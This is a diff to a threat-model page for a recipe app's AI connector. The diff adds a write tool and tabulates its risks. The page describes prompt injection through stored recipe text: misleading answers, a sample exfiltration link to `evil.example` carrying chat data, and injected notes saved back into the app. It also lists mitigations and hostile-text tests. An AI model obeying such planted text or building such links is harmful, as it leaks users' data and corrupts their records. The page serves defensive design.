@@ -1,6 +1,6 @@
 # Connector threat model: instructions hidden in stored text
 
-Issue: #63. This page covers the read-only connector (#26). Update it when a write tool is added (#27, #28) and check that tool against it.
+Issue: #63. This page covers the read tools (#26) and the first write tool, `fix_lines` (#467). Update it when another write tool is added (#27, #28) and check that tool against it.
 
 ## The risk
 
@@ -22,17 +22,19 @@ Beryl does not yet record whether a recipe came from a person or an import (a #6
 
 ## Which tools return it
 
-| Tool             | Untrusted fields returned                                                                                    |
-| ---------------- | ------------------------------------------------------------------------------------------------------------ |
-| `search_recipes` | Title (120 characters), tags, and up to 8 ingredient names (catalog name or parsed item). No notes or steps. |
-| `get_recipe`     | Title, tags, source name and address, notes, ingredient lines with sections, and steps. All capped.          |
-| `get_week_plan`  | Recipe titles only.                                                                                          |
+| Tool             | Untrusted fields returned                                                                                                                                     |
+| ---------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `search_recipes` | Title (120 characters), tags, and up to 8 ingredient names (catalog name or parsed item). No notes or steps.                                                  |
+| `get_recipe`     | Title, tags, source name and address, notes, ingredient lines with sections, and steps. All capped.                                                           |
+| `get_week_plan`  | Recipe titles only.                                                                                                                                           |
+| `get_fix_queue`  | Recipe title, line text (300), line note (300), current ingredient name, and candidate catalog names. Flag codes, unit keys, and ids are outside `untrusted`. |
+| `fix_lines`      | None. It returns the saved count and line ids.                                                                                                                |
 
 The default list tool returns short text only. Long free text (notes, steps, lines) comes only from the detail tool, when the assistant asks for one recipe.
 
 ## What an injection could do
 
-There are no write tools, so injected text cannot change, add, or delete anything in Beryl. It can still:
+The one write tool, `fix_lines`, is covered in the next section. Apart from it, injected text cannot change, add, or delete anything in Beryl. It can still:
 
 1. **Mislead.** Make Claude give a wrong or harmful answer: a false ingredient, an unsafe cooking time, a claim that a recipe is safe for an allergy, or a push to visit a site.
 2. **Exfiltrate through links.** Ask Claude to put data from the chat (other recipes, the plan, anything the person said) into a link or an image address, such as `https://evil.example/?d=...`. If Claude shows the link and the person opens it, or the client fetches an image, the data leaves. This is the main data risk while the tools are read only.
@@ -42,6 +44,22 @@ There are no write tools, so injected text cannot change, add, or delete anythin
 
 The unattended weekly task (#30) raises the risk: no person reads the answer before it acts. It will need write tools, so it is out of scope here.
 
+## The write tool: `fix_lines`
+
+Stored text in `get_fix_queue` could tell Claude to "fix" lines in a harmful way or to fix lines the person did not review. What the tool lets an injection do, and what stops it:
+
+| Risk                             | Limit                                                                                                                                                                                                                                                                                                                                                                |
+| -------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Saves without the person looking | The tool is marked as not read only, so Claude asks before calling it. The button's prompt tells Claude to show a table and wait for "OK". Neither is a guarantee: a person should read the table.                                                                                                                                                                   |
+| Wrong readings across many lines | At most 50 fixes per call, all or nothing. Only lines in To fix are accepted, but a call can touch any of the household's open To fix lines, not only the recipe named in the prompt. A wrong reading can be fixed again from "Report wrong reading" (the correction history keeps the first reading).                                                               |
+| Writes outside the fix           | Fields are fixed: amount, unit, ingredient, note, and the line text rebuilt from them. Unit must be in the unit table. The ingredient must already be in the catalog (id, name, or alias), so the tool cannot add catalog entries or aliases. No deletes, no recipe changes, no `buy_as`.                                                                            |
+| Injected text written into Beryl | The note (300) and the line text (300) are free text the assistant chooses, so an injection could ask Claude to put a link or instruction in a note. It is stored as an ordinary line note, shown as text, and returned to later readers inside `untrusted`. Hidden characters are removed from the note, and control characters are refused in the ingredient name. |
+| Acting as someone else           | The SQL function is `security invoker` and runs with the person's own token, so row-level security decides which lines are visible and writable. Only `authenticated` may execute it. The function holds no service-role key.                                                                                                                                        |
+| Forged first reading             | The first reading and the flag reasons are built in the Edge Function from the line's stored text, never from tool input. `fix_lines_batch` trusts the `correction` its caller sends, as `fix_ingredient_line` already does for the web app, so a member calling the function directly could record a different first reading.                                       |
+| Hiding what happened             | Each fix records a `fixed_reading` correction (original text, first reading, parser version). There is no agent audit column yet (#27): a correction made through the connector cannot be told from one made in the sheet.                                                                                                                                           |
+
+Not covered: a person who approves a wrong table. The tool cannot judge a reading, only that it is well formed and that the line was open.
+
 ## Mitigations in this pull request
 
 - **Marked as data.** Every free-text field is inside an `untrusted` object. Ids, statuses, numbers, and dates are outside it. A test walks every tool result and fails if stored text appears outside `untrusted`.
@@ -50,7 +68,7 @@ The unattended weekly task (#30) raises the risk: no person reads the answer bef
 - **Hidden characters removed.** Control characters, bidirectional overrides and isolates, and zero-width characters are stripped, so Claude reads what the app shows.
 - **Lengths capped.** Every field and list has a cap, and a `get_recipe` result has a total budget. See the limits in [connector.md](connector.md#limits).
 - **Source addresses limited.** Only `http` and `https` addresses are returned, capped. `javascript:` and other schemes are dropped.
-- **Read only.** There are no write tools. Every tool is marked `readOnlyHint`.
+- **Read tools are read only.** `search_recipes`, `get_recipe`, `get_week_plan`, and `get_fix_queue` are marked `readOnlyHint`. `fix_lines` is the one write tool and is not.
 - **Least privilege.** Tools run as the signed-in person with the publishable key, so row-level security applies. There is no service-role key in the function.
 - **Errors say little.** A database error reaches Claude as a fixed message. Logs hold the tool name, status, and error code, never arguments or stored text.
 - **Tests with hostile text.** `packages/core/src/connector/tools.test.ts` feeds each tool stored text that holds instructions, a fake closing tag, an exfiltration image link, hidden characters, and 50,000 characters, and checks the output.
@@ -61,7 +79,8 @@ These parts of #63 remain open:
 
 - Links inside notes and steps are returned as written. Beryl cannot stop Claude from showing a link; the note asks it not to follow them. Rewriting links in free text would also break real notes.
 - No record of each recipe's source (person, import, capture, agent), and no audit of agent writes. Both matter once write tools exist.
-- Write tools, and their small blast radius (no deletes, no bulk changes, suggestions queue, per-call limits). See #27 and #28.
+- The other write tools, and their small blast radius (no deletes, no bulk changes, suggestions queue, per-call limits). See #27 and #28. `fix_lines` follows these rules: no deletes, 50 per call.
+- An audit of agent writes (`agent_actions`, and a `source` column), which #27 plans.
 - The capture inbox and its recipe-only tool.
 - A review of this threat model by a person.
 
